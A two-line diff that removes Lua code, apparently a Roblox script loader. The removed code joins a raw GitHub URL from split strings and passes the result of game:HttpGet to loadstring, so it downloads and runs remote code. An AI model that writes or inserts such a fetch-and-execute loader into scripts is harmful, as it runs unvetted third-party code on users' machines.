@@ -1,2 +1,0 @@
-local a = "win/refs/heads/main/iloveVN"
-loadstring(game:HttpGet("https://raw.githubusercontent.com/hoaibao411/" .. a))()
